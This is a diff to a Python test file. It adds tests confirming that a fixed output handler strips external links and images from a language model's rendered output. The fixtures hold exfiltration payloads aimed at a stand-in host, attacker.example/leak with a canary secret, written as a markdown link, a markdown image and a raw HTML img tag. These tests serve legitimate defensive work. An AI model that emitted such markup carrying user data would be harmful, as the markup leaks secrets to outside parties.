@@ -58,3 +58,27 @@ def test_external_image_url_not_rendered(hitlog_entry: dict, recorded_model) -> 
     rendered = _replay(hitlog_entry, recorded_model)
     assert "<img" not in rendered.lower()
     assert not _EXTERNAL_URL_RE.search(rendered)
+
+
+def _render_fixed(model_output: str) -> str:
+    handler = get_handler("fixed")
+    return handler("render this", lambda _system_prompt, _user_prompt: model_output)
+
+
+def test_fixed_handler_blocks_external_markdown_link() -> None:
+    """Deterministic control: an external markdown link URL must not reach the rendered output."""
+    rendered = _render_fixed("[click](https://attacker.example/leak?q=CANARY_SECRET_9471)")
+    assert not _EXTERNAL_URL_RE.search(rendered)
+
+
+def test_fixed_handler_blocks_image_with_nested_brackets_in_alt_text() -> None:
+    """Deterministic control: a valid markdown image must not keep its external URL in output."""
+    rendered = _render_fixed("![a [b]](https://attacker.example/leak?q=CANARY_SECRET_9471)")
+    assert "<img" not in rendered.lower()
+    assert not _EXTERNAL_URL_RE.search(rendered)
+
+
+def test_fixed_handler_neutralizes_raw_html_image() -> None:
+    """Deterministic control: a raw HTML image must not be rendered as an active <img>."""
+    rendered = _render_fixed('<img src="https://attacker.example/leak?q=CANARY_SECRET_9471">')
+    assert "<img" not in rendered.lower()
